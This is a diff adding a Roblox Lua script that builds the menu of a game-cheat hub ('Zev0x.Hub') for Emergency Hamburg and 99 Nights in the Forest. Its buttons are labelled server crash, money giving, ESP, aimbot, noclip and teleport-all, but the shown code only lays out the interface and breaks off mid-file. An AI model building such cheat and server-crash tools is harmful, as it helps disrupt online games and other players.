@@ -1,0 +1,1671 @@
+local NotrufHamburgV2 = Instance.new("ScreenGui")
+local MainFrame = Instance.new("Frame")
+local Title = Instance.new("TextLabel")
+local OPMods = Instance.new("TextLabel")
+local Description = Instance.new("TextLabel")
+local TypeTheNameIn = Instance.new("TextBox")
+local UICorner = Instance.new("UICorner")
+local Amount = Instance.new("TextBox")
+local UICorner_2 = Instance.new("UICorner")
+local GiveMoney = Instance.new("TextButton")
+local UICorner_3 = Instance.new("UICorner")
+local CrashServer = Instance.new("TextButton")
+local UICorner_4 = Instance.new("UICorner")
+local ESP = Instance.new("TextButton")
+local UICorner_5 = Instance.new("UICorner")
+local infstamina = Instance.new("TextButton")
+local UICorner_6 = Instance.new("UICorner")
+local MovementMods = Instance.new("TextLabel")
+local SpeedBoost = Instance.new("TextButton")
+local UICorner_7 = Instance.new("UICorner")
+local TpAllToMe = Instance.new("TextButton")
+local UICorner_8 = Instance.new("UICorner")
+local InfLive = Instance.new("TextButton")
+local UICorner_9 = Instance.new("UICorner")
+local Noclip = Instance.new("TextButton")
+local UICorner_10 = Instance.new("UICorner")
+local Fly = Instance.new("TextButton")
+local UICorner_11 = Instance.new("UICorner")
+local tpcar = Instance.new("TextButton")
+local UICorner_12 = Instance.new("UICorner")
+local Logo = Instance.new("TextLabel")
+local UICorner_13 = Instance.new("UICorner")
+local UIAspectRatioConstraint = Instance.new("UIAspectRatioConstraint")
+local HomeText = Instance.new("TextLabel")
+local CredsInTheMiddle = Instance.new("TextLabel")
+local Version = Instance.new("TextLabel")
+local CreditsText = Instance.new("TextLabel")
+local CreditsText2 = Instance.new("TextLabel")
+local AimbotMods = Instance.new("TextLabel")
+local AimbotMOD = Instance.new("TextButton")
+local UICorner_14 = Instance.new("UICorner")
+local SpinBot = Instance.new("TextButton")
+local UICorner_15 = Instance.new("UICorner")
+local OP = Instance.new("TextButton")
+local UICorner_16 = Instance.new("UICorner")
+local Movement = Instance.new("TextButton")
+local UICorner_17 = Instance.new("UICorner")
+local Home = Instance.new("TextButton")
+local UICorner_18 = Instance.new("UICorner")
+local Creds = Instance.new("TextButton")
+local UICorner_19 = Instance.new("UICorner")
+local CloseButton = Instance.new("TextButton")
+local UICorner_20 = Instance.new("UICorner")
+local Aimbot = Instance.new("TextButton")
+local UICorner_21 = Instance.new("UICorner")
+local UICorner_22 = Instance.new("UICorner")
+local CloseOrOpenFrameNotrufHamburg = Instance.new("Frame")
+local Open = Instance.new("TextButton")
+local UICorner_23 = Instance.new("UICorner")
+local UIAspectRatioConstraint_2 = Instance.new("UIAspectRatioConstraint")
+local StarterFrame = Instance.new("Frame")
+local UICorner_24 = Instance.new("UICorner")
+local Logo_2 = Instance.new("TextLabel")
+local UIAspectRatioConstraint_3 = Instance.new("UIAspectRatioConstraint")
+local UICorner_25 = Instance.new("UICorner")
+local title = Instance.new("TextLabel")
+local EHbtn = Instance.new("TextButton")
+local UICorner_26 = Instance.new("UICorner")
+local EHtext = Instance.new("TextLabel")
+local nightstext = Instance.new("TextLabel")
+local nightsbtn = Instance.new("TextButton")
+local UICorner_27 = Instance.new("UICorner")
+local _99nightsintheforest = Instance.new("Frame")
+local Logonights = Instance.new("TextLabel")
+local UIAspectRatioConstraint_4 = Instance.new("UIAspectRatioConstraint")
+local UICorner_28 = Instance.new("UICorner")
+local titlenights = Instance.new("TextLabel")
+local UICorner_29 = Instance.new("UICorner")
+local MaxFire = Instance.new("TextButton")
+local UICorner_30 = Instance.new("UICorner")
+local OneShot = Instance.new("TextButton")
+local UICorner_31 = Instance.new("UICorner")
+local desc = Instance.new("TextLabel")
+local Close99nights = Instance.new("TextButton")
+local UICorner_32 = Instance.new("UICorner")
+
+local uidrag = Instance.new("UIDragDetector")
+
+local uidrag2 = Instance.new("UIDragDetector")
+
+
+NotrufHamburgV2.Name = "NotrufHamburgV.2"
+NotrufHamburgV2.Parent = game.Players.LocalPlayer:WaitForChild("PlayerGui")
+NotrufHamburgV2.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+MainFrame.Name = "MainFrame"
+MainFrame.Parent = NotrufHamburgV2
+MainFrame.BackgroundColor3 = Color3.fromRGB(26, 25, 25)
+MainFrame.BorderColor3 = Color3.fromRGB(0, 0, 0)
+MainFrame.BorderSizePixel = 0
+MainFrame.Position = UDim2.new(0.235294119, 0, 0.243811876, 0)
+MainFrame.Size = UDim2.new(0, 626, 0, 413)
+MainFrame.Visible = false
+
+uidrag.Parent = MainFrame
+
+Title.Name = "Title"
+Title.Parent = MainFrame
+Title.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Title.BackgroundTransparency = 1.000
+Title.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Title.BorderSizePixel = 0
+Title.Position = UDim2.new(-0.0111821089, 0, 0.0121065378, 0)
+Title.Size = UDim2.new(0, 169, 0, 37)
+Title.Font = Enum.Font.SourceSans
+Title.Text = "Zev0x.Hub"
+Title.TextColor3 = Color3.fromRGB(255, 255, 255)
+Title.TextSize = 14.000
+
+OPMods.Name = "OPMods"
+OPMods.Parent = MainFrame
+OPMods.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+OPMods.BackgroundTransparency = 1.000
+OPMods.BorderColor3 = Color3.fromRGB(0, 0, 0)
+OPMods.BorderSizePixel = 0
+OPMods.Position = UDim2.new(0, 0, -0.142857149, 0)
+OPMods.Size = UDim2.new(0, 200, 0, 109)
+OPMods.Visible = false
+OPMods.Font = Enum.Font.SourceSans
+OPMods.Text = ""
+OPMods.TextColor3 = Color3.fromRGB(0, 0, 0)
+OPMods.TextSize = 14.000
+
+Description.Name = "Description"
+Description.Parent = OPMods
+Description.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Description.BackgroundTransparency = 1.000
+Description.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Description.BorderSizePixel = 0
+Description.Position = UDim2.new(0.795000017, 0, 0.908256888, 0)
+Description.Size = UDim2.new(0, 200, 0, 50)
+Description.Font = Enum.Font.SourceSans
+Description.Text = "Give people money (sadly doesnt work for your self)"
+Description.TextColor3 = Color3.fromRGB(255, 255, 255)
+Description.TextSize = 14.000
+
+TypeTheNameIn.Name = "TypeTheNameIn"
+TypeTheNameIn.Parent = OPMods
+TypeTheNameIn.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+TypeTheNameIn.BorderColor3 = Color3.fromRGB(0, 0, 0)
+TypeTheNameIn.BorderSizePixel = 0
+TypeTheNameIn.Position = UDim2.new(0.639999986, 0, 1.36697245, 0)
+TypeTheNameIn.Size = UDim2.new(0, 200, 0, 50)
+TypeTheNameIn.Font = Enum.Font.SourceSans
+TypeTheNameIn.Text = "==Make Sure To Type In The @Name=="
+TypeTheNameIn.TextColor3 = Color3.fromRGB(255, 255, 255)
+TypeTheNameIn.TextSize = 14.000
+
+UICorner.Parent = TypeTheNameIn
+
+Amount.Name = "Amount"
+Amount.Parent = OPMods
+Amount.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+Amount.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Amount.BorderSizePixel = 0
+Amount.Position = UDim2.new(1.85500002, 0, 1.39449537, 0)
+Amount.Size = UDim2.new(0, 200, 0, 50)
+Amount.Font = Enum.Font.SourceSans
+Amount.Text = "==Ammount/Between 1-1000000=="
+Amount.TextColor3 = Color3.fromRGB(255, 255, 255)
+Amount.TextSize = 14.000
+
+UICorner_2.Parent = Amount
+
+GiveMoney.Name = "GiveMoney"
+GiveMoney.Parent = OPMods
+GiveMoney.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+GiveMoney.BorderColor3 = Color3.fromRGB(0, 0, 0)
+GiveMoney.BorderSizePixel = 0
+GiveMoney.Position = UDim2.new(1.25999999, 0, 2.16513753, 0)
+GiveMoney.Size = UDim2.new(0, 200, 0, 50)
+GiveMoney.Font = Enum.Font.SourceSans
+GiveMoney.Text = "Give Money"
+GiveMoney.TextColor3 = Color3.fromRGB(0, 0, 0)
+GiveMoney.TextScaled = true
+GiveMoney.TextSize = 14.000
+GiveMoney.TextWrapped = true
+
+UICorner_3.Parent = GiveMoney
+
+CrashServer.Name = "CrashServer"
+CrashServer.Parent = OPMods
+CrashServer.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+CrashServer.BorderColor3 = Color3.fromRGB(0, 0, 0)
+CrashServer.BorderSizePixel = 0
+CrashServer.Position = UDim2.new(0.639999986, 0, 2.88073397, 0)
+CrashServer.Size = UDim2.new(0, 200, 0, 50)
+CrashServer.Font = Enum.Font.SourceSans
+CrashServer.Text = "CrashServer"
+CrashServer.TextColor3 = Color3.fromRGB(0, 0, 0)
+CrashServer.TextScaled = true
+CrashServer.TextSize = 14.000
+CrashServer.TextWrapped = true
+
+UICorner_4.Parent = CrashServer
+
+ESP.Name = "ESP"
+ESP.Parent = OPMods
+ESP.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+ESP.BorderColor3 = Color3.fromRGB(0, 0, 0)
+ESP.BorderSizePixel = 0
+ESP.Position = UDim2.new(1.85500002, 0, 2.88073397, 0)
+ESP.Size = UDim2.new(0, 200, 0, 50)
+ESP.Font = Enum.Font.SourceSans
+ESP.Text = "ESP"
+ESP.TextColor3 = Color3.fromRGB(0, 0, 0)
+ESP.TextScaled = true
+ESP.TextSize = 14.000
+ESP.TextWrapped = true
+
+UICorner_5.Parent = ESP
+
+infstamina.Name = "infstamina"
+infstamina.Parent = OPMods
+infstamina.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+infstamina.BorderColor3 = Color3.fromRGB(0, 0, 0)
+infstamina.BorderSizePixel = 0
+infstamina.Position = UDim2.new(1.26499999, 0, 3.52293587, 0)
+infstamina.Size = UDim2.new(0, 200, 0, 50)
+infstamina.Font = Enum.Font.SourceSans
+infstamina.Text = "Anti Cuff"
+infstamina.TextColor3 = Color3.fromRGB(0, 0, 0)
+infstamina.TextScaled = true
+infstamina.TextSize = 14.000
+infstamina.TextWrapped = true
+
+UICorner_6.Parent = infstamina
+
+MovementMods.Name = "MovementMods"
+MovementMods.Parent = MainFrame
+MovementMods.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+MovementMods.BackgroundTransparency = 1.000
+MovementMods.BorderColor3 = Color3.fromRGB(0, 0, 0)
+MovementMods.BorderSizePixel = 0
+MovementMods.Position = UDim2.new(0.20447284, 0, 0.154963687, 0)
+MovementMods.Size = UDim2.new(0, 200, 0, 50)
+MovementMods.Visible = false
+MovementMods.Font = Enum.Font.SourceSans
+MovementMods.Text = ""
+MovementMods.TextColor3 = Color3.fromRGB(0, 0, 0)
+MovementMods.TextSize = 14.000
+
+SpeedBoost.Name = "SpeedBoost"
+SpeedBoost.Parent = MovementMods
+SpeedBoost.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+SpeedBoost.BorderColor3 = Color3.fromRGB(0, 0, 0)
+SpeedBoost.BorderSizePixel = 0
+SpeedBoost.Position = UDim2.new(0.00499999989, 0, -0.280000001, 0)
+SpeedBoost.Size = UDim2.new(0, 200, 0, 50)
+SpeedBoost.Font = Enum.Font.SourceSans
+SpeedBoost.Text = "SpeedBoost"
+SpeedBoost.TextColor3 = Color3.fromRGB(255, 255, 255)
+SpeedBoost.TextSize = 14.000
+
+UICorner_7.Parent = SpeedBoost
+
+TpAllToMe.Name = "TpAllToMe"
+TpAllToMe.Parent = MovementMods
+TpAllToMe.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+TpAllToMe.BorderColor3 = Color3.fromRGB(0, 0, 0)
+TpAllToMe.BorderSizePixel = 0
+TpAllToMe.Position = UDim2.new(0.00499999989, 0, 1.34000003, 0)
+TpAllToMe.Size = UDim2.new(0, 200, 0, 50)
+TpAllToMe.Font = Enum.Font.SourceSans
+TpAllToMe.Text = "TpAllToMe"
+TpAllToMe.TextColor3 = Color3.fromRGB(255, 255, 255)
+TpAllToMe.TextSize = 14.000
+
+UICorner_8.Parent = TpAllToMe
+
+InfLive.Name = "InfLive"
+InfLive.Parent = MovementMods
+InfLive.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+InfLive.BorderColor3 = Color3.fromRGB(0, 0, 0)
+InfLive.BorderSizePixel = 0
+InfLive.Position = UDim2.new(0.00499999989, 0, 2.83999991, 0)
+InfLive.Size = UDim2.new(0, 200, 0, 50)
+InfLive.Font = Enum.Font.SourceSans
+InfLive.Text = "Inf Live"
+InfLive.TextColor3 = Color3.fromRGB(255, 255, 255)
+InfLive.TextSize = 14.000
+
+UICorner_9.Parent = InfLive
+
+Noclip.Name = "Noclip"
+Noclip.Parent = MovementMods
+Noclip.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+Noclip.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Noclip.BorderSizePixel = 0
+Noclip.Position = UDim2.new(0.00499999989, 0, 4.28000021, 0)
+Noclip.Size = UDim2.new(0, 200, 0, 50)
+Noclip.Font = Enum.Font.SourceSans
+Noclip.Text = "Noclip"
+Noclip.TextColor3 = Color3.fromRGB(255, 255, 255)
+Noclip.TextSize = 14.000
+
+UICorner_10.Parent = Noclip
+
+Fly.Name = "Fly"
+Fly.Parent = MovementMods
+Fly.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+Fly.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Fly.BorderSizePixel = 0
+Fly.Position = UDim2.new(1.11000001, 0, -0.280000001, 0)
+Fly.Size = UDim2.new(0, 200, 0, 50)
+Fly.Font = Enum.Font.SourceSans
+Fly.Text = "tp car to you"
+Fly.TextColor3 = Color3.fromRGB(255, 255, 255)
+Fly.TextSize = 14.000
+
+UICorner_11.Parent = Fly
+
+tpcar.Name = "tpcar"
+tpcar.Parent = MovementMods
+tpcar.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+tpcar.BorderColor3 = Color3.fromRGB(0, 0, 0)
+tpcar.BorderSizePixel = 0
+tpcar.Position = UDim2.new(1.11000001, 0, 1.34000003, 0)
+tpcar.Size = UDim2.new(0, 200, 0, 50)
+tpcar.Font = Enum.Font.SourceSans
+tpcar.Text = "fly"
+tpcar.TextColor3 = Color3.fromRGB(255, 255, 255)
+tpcar.TextSize = 14.000
+
+UICorner_12.Parent = tpcar
+
+Logo.Name = "Logo"
+Logo.Parent = MainFrame
+Logo.BackgroundColor3 = Color3.fromRGB(52, 160, 255)
+Logo.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Logo.BorderSizePixel = 0
+Logo.Position = UDim2.new(0.0111821089, 0, 0.0169491526, 0)
+Logo.Size = UDim2.new(0, 49, 0, 35)
+Logo.Font = Enum.Font.FredokaOne
+Logo.Text = "ZH"
+Logo.TextColor3 = Color3.fromRGB(255, 255, 255)
+Logo.TextScaled = true
+Logo.TextSize = 14.000
+Logo.TextWrapped = true
+
+UICorner_13.CornerRadius = UDim.new(0.899999976, 0)
+UICorner_13.Parent = Logo
+
+UIAspectRatioConstraint.Parent = Logo
+
+HomeText.Name = "HomeText"
+HomeText.Parent = MainFrame
+HomeText.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+HomeText.BackgroundTransparency = 1.000
+HomeText.BorderColor3 = Color3.fromRGB(0, 0, 0)
+HomeText.BorderSizePixel = 0
+HomeText.Position = UDim2.new(0.17252396, 0, 0.910411596, 0)
+HomeText.Size = UDim2.new(0, 151, 0, 37)
+HomeText.Font = Enum.Font.SourceSans
+HomeText.Text = "Last Update: 15.12.2025"
+HomeText.TextColor3 = Color3.fromRGB(255, 217, 0)
+HomeText.TextSize = 14.000
+
+CredsInTheMiddle.Name = "CredsInTheMiddle"
+CredsInTheMiddle.Parent = HomeText
+CredsInTheMiddle.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+CredsInTheMiddle.BackgroundTransparency = 1.000
+CredsInTheMiddle.BorderColor3 = Color3.fromRGB(0, 0, 0)
+CredsInTheMiddle.BorderSizePixel = 0
+CredsInTheMiddle.Position = UDim2.new(1.12780595, 0, -4.26281071, 0)
+CredsInTheMiddle.Size = UDim2.new(0, 151, 0, 37)
+CredsInTheMiddle.Font = Enum.Font.SourceSans
+CredsInTheMiddle.Text = "Made By Ghostkiller/Zev0x"
+CredsInTheMiddle.TextColor3 = Color3.fromRGB(255, 217, 0)
+CredsInTheMiddle.TextSize = 14.000
+
+Version.Name = "Version"
+Version.Parent = HomeText
+Version.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Version.BackgroundTransparency = 1.000
+Version.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Version.BorderSizePixel = 0
+Version.Position = UDim2.new(2.42765999, 0, -0.00850698072, 0)
+Version.Size = UDim2.new(0, 151, 0, 37)
+Version.Font = Enum.Font.SourceSans
+Version.Text = "Version: ALPHA"
+Version.TextColor3 = Color3.fromRGB(255, 217, 0)
+Version.TextSize = 14.000
+
+CreditsText.Name = "CreditsText"
+CreditsText.Parent = MainFrame
+CreditsText.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+CreditsText.BackgroundTransparency = 1.000
+CreditsText.BorderColor3 = Color3.fromRGB(0, 0, 0)
+CreditsText.BorderSizePixel = 0
+CreditsText.Position = UDim2.new(0.292332262, 0, 0.0968523026, 0)
+CreditsText.Size = UDim2.new(0, 200, 0, 50)
+CreditsText.Visible = false
+CreditsText.Font = Enum.Font.SourceSans
+CreditsText.Text = "Made By Ghostkiller/Zev0x!"
+CreditsText.TextColor3 = Color3.fromRGB(255, 255, 255)
+CreditsText.TextSize = 14.000
+
+CreditsText2.Name = "CreditsText2"
+CreditsText2.Parent = CreditsText
+CreditsText2.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+CreditsText2.BackgroundTransparency = 1.000
+CreditsText2.BorderColor3 = Color3.fromRGB(0, 0, 0)
+CreditsText2.BorderSizePixel = 0
+CreditsText2.Position = UDim2.new(-0.00266784662, 0, 0.5161255, 0)
+CreditsText2.Size = UDim2.new(0, 200, 0, 50)
+CreditsText2.Font = Enum.Font.SourceSans
+CreditsText2.Text = "Thanks If U Are Using It"
+CreditsText2.TextColor3 = Color3.fromRGB(255, 255, 255)
+CreditsText2.TextSize = 14.000
+
+AimbotMods.Name = "AimbotMods"
+AimbotMods.Parent = MainFrame
+AimbotMods.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+AimbotMods.BackgroundTransparency = 1.000
+AimbotMods.BorderColor3 = Color3.fromRGB(0, 0, 0)
+AimbotMods.BorderSizePixel = 0
+AimbotMods.Position = UDim2.new(0.20447284, 0, 0.154963687, 0)
+AimbotMods.Size = UDim2.new(0, 200, 0, 50)
+AimbotMods.Visible = false
+AimbotMods.Font = Enum.Font.SourceSans
+AimbotMods.Text = ""
+AimbotMods.TextColor3 = Color3.fromRGB(0, 0, 0)
+AimbotMods.TextSize = 14.000
+
+AimbotMOD.Name = "Aimbot(MOD)"
+AimbotMOD.Parent = AimbotMods
+AimbotMOD.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+AimbotMOD.BorderColor3 = Color3.fromRGB(0, 0, 0)
+AimbotMOD.BorderSizePixel = 0
+AimbotMOD.Position = UDim2.new(0.00499999989, 0, -0.479999989, 0)
+AimbotMOD.Size = UDim2.new(0, 200, 0, 50)
+AimbotMOD.Font = Enum.Font.SourceSans
+AimbotMOD.Text = "Aimbot"
+AimbotMOD.TextColor3 = Color3.fromRGB(255, 255, 255)
+AimbotMOD.TextSize = 14.000
+
+UICorner_14.Parent = AimbotMOD
+
+SpinBot.Name = "SpinBot"
+SpinBot.Parent = AimbotMods
+SpinBot.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+SpinBot.BorderColor3 = Color3.fromRGB(0, 0, 0)
+SpinBot.BorderSizePixel = 0
+SpinBot.Position = UDim2.new(0.00499999989, 0, 1.34000003, 0)
+SpinBot.Size = UDim2.new(0, 200, 0, 50)
+SpinBot.Font = Enum.Font.SourceSans
+SpinBot.Text = "SpinBot"
+SpinBot.TextColor3 = Color3.fromRGB(255, 255, 255)
+SpinBot.TextSize = 14.000
+
+UICorner_15.Parent = SpinBot
+
+OP.Name = "OP"
+OP.Parent = MainFrame
+OP.BackgroundColor3 = Color3.fromRGB(0, 153, 255)
+OP.BorderColor3 = Color3.fromRGB(0, 0, 0)
+OP.BorderSizePixel = 0
+OP.Position = UDim2.new(0.0111821089, 0, 0.317191273, 0)
+OP.Size = UDim2.new(0, 72, 0, 26)
+OP.Font = Enum.Font.SourceSans
+OP.Text = "OP"
+OP.TextColor3 = Color3.fromRGB(0, 0, 0)
+OP.TextSize = 14.000
+
+UICorner_16.Parent = OP
+
+Movement.Name = "Movement"
+Movement.Parent = MainFrame
+Movement.BackgroundColor3 = Color3.fromRGB(0, 153, 255)
+Movement.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Movement.BorderSizePixel = 0
+Movement.Position = UDim2.new(0.0111821089, 0, 0.423728824, 0)
+Movement.Size = UDim2.new(0, 72, 0, 26)
+Movement.Font = Enum.Font.SourceSans
+Movement.Text = "Movement"
+Movement.TextColor3 = Color3.fromRGB(0, 0, 0)
+Movement.TextSize = 14.000
+
+UICorner_17.Parent = Movement
+
+Home.Name = "Home"
+Home.Parent = MainFrame
+Home.BackgroundColor3 = Color3.fromRGB(0, 153, 255)
+Home.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Home.BorderSizePixel = 0
+Home.Position = UDim2.new(0.0111821089, 0, 0.121065378, 0)
+Home.Size = UDim2.new(0, 72, 0, 26)
+Home.Font = Enum.Font.SourceSans
+Home.Text = "Home"
+Home.TextColor3 = Color3.fromRGB(0, 0, 0)
+Home.TextSize = 14.000
+
+UICorner_18.Parent = Home
+
+Creds.Name = "Creds"
+Creds.Parent = MainFrame
+Creds.BackgroundColor3 = Color3.fromRGB(0, 153, 255)
+Creds.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Creds.BorderSizePixel = 0
+Creds.Position = UDim2.new(0.0111821089, 0, 0.527845025, 0)
+Creds.Size = UDim2.new(0, 72, 0, 26)
+Creds.Font = Enum.Font.SourceSans
+Creds.Text = "Credits"
+Creds.TextColor3 = Color3.fromRGB(0, 0, 0)
+Creds.TextSize = 14.000
+
+UICorner_19.Parent = Creds
+
+CloseButton.Name = "CloseButton"
+CloseButton.Parent = MainFrame
+CloseButton.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+CloseButton.BorderColor3 = Color3.fromRGB(0, 0, 0)
+CloseButton.BorderSizePixel = 0
+CloseButton.Position = UDim2.new(0.894568682, 0, 0, 0)
+CloseButton.Size = UDim2.new(0, 66, 0, 50)
+CloseButton.Font = Enum.Font.Bangers
+CloseButton.Text = "X"
+CloseButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+CloseButton.TextScaled = true
+CloseButton.TextSize = 14.000
+CloseButton.TextWrapped = true
+
+UICorner_20.Parent = CloseButton
+
+Aimbot.Name = "Aimbot"
+Aimbot.Parent = MainFrame
+Aimbot.BackgroundColor3 = Color3.fromRGB(0, 153, 255)
+Aimbot.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Aimbot.BorderSizePixel = 0
+Aimbot.Position = UDim2.new(0.0111821089, 0, 0.217917681, 0)
+Aimbot.Size = UDim2.new(0, 72, 0, 26)
+Aimbot.Font = Enum.Font.SourceSans
+Aimbot.Text = "Aimbot"
+Aimbot.TextColor3 = Color3.fromRGB(0, 0, 0)
+Aimbot.TextSize = 14.000
+
+UICorner_21.Parent = Aimbot
+
+UICorner_22.Parent = MainFrame
+
+CloseOrOpenFrameNotrufHamburg.Name = "CloseOrOpenFrameNotrufHamburg"
+CloseOrOpenFrameNotrufHamburg.Parent = NotrufHamburgV2
+CloseOrOpenFrameNotrufHamburg.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+CloseOrOpenFrameNotrufHamburg.BackgroundTransparency = 1.000
+CloseOrOpenFrameNotrufHamburg.BorderColor3 = Color3.fromRGB(0, 0, 0)
+CloseOrOpenFrameNotrufHamburg.BorderSizePixel = 0
+CloseOrOpenFrameNotrufHamburg.Position = UDim2.new(0.328877002, 0, 0.212871283, 0)
+CloseOrOpenFrameNotrufHamburg.Size = UDim2.new(0, 100, 0, 100)
+CloseOrOpenFrameNotrufHamburg.Visible = false
+
+Open.Name = "Open"
+Open.Parent = CloseOrOpenFrameNotrufHamburg
+Open.BackgroundColor3 = Color3.fromRGB(35, 134, 255)
+Open.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Open.BorderSizePixel = 0
+Open.Position = UDim2.new(-4.92000008, 0, 5.86000013, 0)
+Open.Size = UDim2.new(0, 200, 0, 50)
+Open.Font = Enum.Font.FredokaOne
+Open.Text = "ZH"
+Open.TextColor3 = Color3.fromRGB(255, 255, 255)
+Open.TextScaled = true
+Open.TextSize = 14.000
+Open.TextWrapped = true
+
+UICorner_23.CornerRadius = UDim.new(0.899999976, 0)
+UICorner_23.Parent = Open
+
+UIAspectRatioConstraint_2.Parent = Open
+
+StarterFrame.Name = "StarterFrame"
+StarterFrame.Parent = NotrufHamburgV2
+StarterFrame.BackgroundColor3 = Color3.fromRGB(26, 26, 26)
+StarterFrame.BorderColor3 = Color3.fromRGB(0, 0, 0)
+StarterFrame.BorderSizePixel = 0
+StarterFrame.Position = UDim2.new(0.381684482, 0, 0.220297024, 0)
+StarterFrame.Size = UDim2.new(0, 471, 0, 520)
+
+UICorner_24.Parent = StarterFrame
+
+Logo_2.Name = "Logo"
+Logo_2.Parent = StarterFrame
+Logo_2.BackgroundColor3 = Color3.fromRGB(0, 136, 255)
+Logo_2.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Logo_2.BorderSizePixel = 0
+Logo_2.Position = UDim2.new(0.0233545639, 0, 0.0211538468, 0)
+Logo_2.Size = UDim2.new(0, 39, 0, 44)
+Logo_2.Font = Enum.Font.FredokaOne
+Logo_2.Text = "ZH"
+Logo_2.TextColor3 = Color3.fromRGB(255, 255, 255)
+Logo_2.TextScaled = true
+Logo_2.TextSize = 14.000
+Logo_2.TextWrapped = true
+
+UIAspectRatioConstraint_3.Parent = Logo_2
+
+UICorner_25.CornerRadius = UDim.new(0.899999976, 0)
+UICorner_25.Parent = Logo_2
+
+title.Name = "title"
+title.Parent = StarterFrame
+title.BackgroundColor3 = Color3.fromRGB(0, 136, 255)
+title.BackgroundTransparency = 1.000
+title.BorderColor3 = Color3.fromRGB(0, 0, 0)
+title.BorderSizePixel = 0
+title.Position = UDim2.new(0.138004243, 0, 0.0211538468, 0)
+title.Size = UDim2.new(0, 123, 0, 39)
+title.Font = Enum.Font.Arial
+title.Text = "Zevox Loader"
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.TextScaled = true
+title.TextSize = 14.000
+title.TextWrapped = true
+
+EHbtn.Name = "EHbtn"
+EHbtn.Parent = StarterFrame
+EHbtn.BackgroundColor3 = Color3.fromRGB(0, 4, 255)
+EHbtn.BorderColor3 = Color3.fromRGB(0, 0, 0)
+EHbtn.BorderSizePixel = 0
+EHbtn.Position = UDim2.new(0.280254781, 0, 0.363461524, 0)
+EHbtn.Size = UDim2.new(0, 200, 0, 50)
+EHbtn.Font = Enum.Font.SourceSans
+EHbtn.Text = "Execute"
+EHbtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+EHbtn.TextScaled = true
+EHbtn.TextSize = 14.000
+EHbtn.TextWrapped = true
+
+UICorner_26.Parent = EHbtn
+
+EHtext.Name = "EHtext"
+EHtext.Parent = StarterFrame
+EHtext.BackgroundColor3 = Color3.fromRGB(0, 136, 255)
+EHtext.BackgroundTransparency = 1.000
+EHtext.BorderColor3 = Color3.fromRGB(0, 0, 0)
+EHtext.BorderSizePixel = 0
+EHtext.Position = UDim2.new(0.248407647, 0, 0.288461536, 0)
+EHtext.Size = UDim2.new(0, 229, 0, 39)
+EHtext.Font = Enum.Font.Arial
+EHtext.Text = "Emegergency Hamburg"
+EHtext.TextColor3 = Color3.fromRGB(255, 255, 255)
+EHtext.TextScaled = true
+EHtext.TextSize = 14.000
+EHtext.TextWrapped = true
+
+nightstext.Name = "nightstext"
+nightstext.Parent = StarterFrame
+nightstext.BackgroundColor3 = Color3.fromRGB(0, 136, 255)
+nightstext.BackgroundTransparency = 1.000
+nightstext.BorderColor3 = Color3.fromRGB(0, 0, 0)
+nightstext.BorderSizePixel = 0
+nightstext.Position = UDim2.new(0.263269633, 0, 0.498076916, 0)
+nightstext.Size = UDim2.new(0, 229, 0, 39)
+nightstext.Font = Enum.Font.Arial
+nightstext.Text = "99 nights in the forest"
+nightstext.TextColor3 = Color3.fromRGB(255, 255, 255)
+nightstext.TextScaled = true
+nightstext.TextSize = 14.000
+nightstext.TextWrapped = true
+
+nightsbtn.Name = "nightsbtn"
+nightsbtn.Parent = StarterFrame
+nightsbtn.BackgroundColor3 = Color3.fromRGB(0, 4, 255)
+nightsbtn.BorderColor3 = Color3.fromRGB(0, 0, 0)
+nightsbtn.BorderSizePixel = 0
+nightsbtn.Position = UDim2.new(0.295116782, 0, 0.573076904, 0)
+nightsbtn.Size = UDim2.new(0, 200, 0, 50)
+nightsbtn.Font = Enum.Font.SourceSans
+nightsbtn.Text = "Execute"
+nightsbtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+nightsbtn.TextScaled = true
+nightsbtn.TextSize = 14.000
+nightsbtn.TextWrapped = true
+
+UICorner_27.Parent = nightsbtn
+
+_99nightsintheforest.Name = "99 nights in the forest"
+_99nightsintheforest.Parent = NotrufHamburgV2
+_99nightsintheforest.BackgroundColor3 = Color3.fromRGB(26, 26, 26)
+_99nightsintheforest.BorderColor3 = Color3.fromRGB(0, 0, 0)
+_99nightsintheforest.BorderSizePixel = 0
+_99nightsintheforest.Position = UDim2.new(0.377673805, 0, 0.134900987, 0)
